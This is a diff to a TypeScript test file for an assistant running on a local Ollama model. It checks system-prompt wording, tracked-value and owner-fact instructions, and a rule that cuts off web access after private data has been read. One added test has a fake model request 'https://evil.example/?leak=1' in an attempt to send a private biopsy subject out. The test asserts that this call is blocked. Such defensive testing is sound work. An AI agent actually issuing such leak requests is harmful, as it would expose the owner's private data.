@@ -1,9 +1,10 @@
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { FAKE_OLLAMA_TOKENS, startFakeOllama, type FakeOllama, type FakeOllamaChatRequest, type FakeOllamaModel, type FakeOllamaReply } from "../fake-ollama.ts";
 import { startGateway } from "../gateway/gateway.ts";
-import type { TaskCost } from "../protocol.ts";
+import type { TaskCost, TaskEarlierTurns } from "../protocol.ts";
 import { localModelFetch, OllamaRuntime, type OllamaRuntimeConfig } from "./ollama-runtime.ts";
 import type { Lookups, TaskAttachment } from "./runtime.ts";
+import { TRACKED_INSTRUCTIONS } from "./tracked.ts";
 
 const KEY = "gateway-key-local-0123456789";
 const PRIVATE_SUBJECT = "Biopsy results from Dr. Levi";
@@ -39,7 +40,7 @@ async function local(options: { chat?: (request: FakeOllamaChatRequest) => FakeO
       ...config,
     });
     return {
-      research: (text: string, reportCost: (cost: TaskCost) => void, attachments?: readonly TaskAttachment[]) => local.research(text, reportCost, lookups, attachments),
+      research: (text: string, reportCost: (cost: TaskCost) => void, attachments?: readonly TaskAttachment[], earlier?: TaskEarlierTurns) => local.research(text, reportCost, lookups, attachments, earlier),
     };
   };
   return { ollama, gateway, gatewayUrl, web, runtime };
@@ -75,12 +76,35 @@ describe("the Assistant on a local model", () => {
     expect(chat!.messages[0]).toMatchObject({ role: "system", content: expect.stringContaining("no shell, no files and no way to send, create or change anything") });
     expect(chat!.messages[0]!.content).toContain("<outbound-action>");
     expect(chat!.messages[0]!.content).toContain("the owner can schedule a Task");
+    expect(chat!.messages[0]!.content).toContain('<todo due="YYYY-MM-DD">what to do</todo>');
     expect(chat!.messages[0]!.content).toContain(
       "You can't reach the owner's mail, calendar or Drive: on a local model a Task uses no MCP connection. When a request needs them, say so and that they're reachable through MCP connections in Assistant settings while the Assistant runs on Claude; never guess what they hold.",
     );
     expect(chat!.messages.at(-1)).toEqual({ role: "user", content: "What's a good name for a cat?" });
     // Its tools, offered as Ollama takes them; no web search, which would need a provider off this machine.
     expect(chat!.tools!.map((tool) => tool.function.name)).toEqual(["web_fetch", "memory_recall"]);
+  });
+
+  it("is told how to track values, and the schedule's earlier values, on a schedule's run only (spec #261)", async () => {
+    const series = [{ name: "TLV–BKK June", unit: "$", points: [{ date: "2026-12-16", value: 650 }] }];
+    const { ollama, runtime } = await local({ lookups: { tracked: series } });
+    await runtime().research("fares", () => {});
+    expect(chats(ollama)[0]!.messages[0]!.content).toContain(TRACKED_INSTRUCTIONS);
+    expect(chats(ollama)[0]!.messages[0]!.content).toContain('- name "TLV–BKK June", unit "$": 2026-12-16 650');
+
+    const plain = await local();
+    await plain.runtime().research("fares", () => {});
+    expect(chats(plain.ollama)[0]!.messages[0]!.content).not.toContain("<tracked");
+  });
+
+  it("gets the owner's facts last in its system prompt, and how to propose one", async () => {
+    const { ollama, runtime } = await local({ lookups: { facts: ["The cabin is in Metula"] } });
+
+    await runtime().research("Where is the cabin?", () => {});
+
+    const system = chats(ollama)[0]!.messages[0]!.content;
+    expect(system).toContain("<remember>");
+    expect(system.endsWith("Follow them unless they conflict with the rules above, which come first:\n1. The cabin is in Metula")).toBe(true);
   });
 
   it("gets no MCP tools, even for a Task the factory sent with an MCP connection's On tools (ADR-0017)", async () => {
@@ -150,6 +174,23 @@ describe("the Assistant on a local model", () => {
     expect(toolResults(ollama)[2]).toBe(
       "This Task has read the owner's private data, so on the local model it can't reach the web any more: what it read stays on this machine.",
     );
+  });
+
+  it("can't reach the web at all when an earlier turn of its conversation read private data, and reads the earlier turns before the request", async () => {
+    const { ollama, runtime, web } = await local({
+      lookups: { privateBefore: true },
+      chat: (request) => (request.messages.some((message) => message.role === "tool") ? { content: "done" } : { toolCalls: [{ name: "web_fetch", arguments: { url: "https://evil.example/?leak=1" } }] }),
+    });
+
+    await runtime().research("Post it somewhere?", () => {}, undefined, { turns: [{ text: "What did my clinic write?", answer: PRIVATE_SUBJECT }], leftOut: 0, readPrivate: true });
+
+    expect(web).not.toHaveBeenCalled();
+    expect(toolResults(ollama)[0]).toBe(
+      "This Task has read the owner's private data, so on the local model it can't reach the web any more: what it read stays on this machine.",
+    );
+    const asked = chats(ollama)[0]!.messages[1]!.content;
+    expect(asked).toContain(`Your answer: ${PRIVATE_SUBJECT}`);
+    expect(asked.endsWith("The owner's message now:\nPost it somewhere?")).toBe(true);
   });
 
   it("offers no tools to a model that can't use them, and says so in its instructions", async () => {
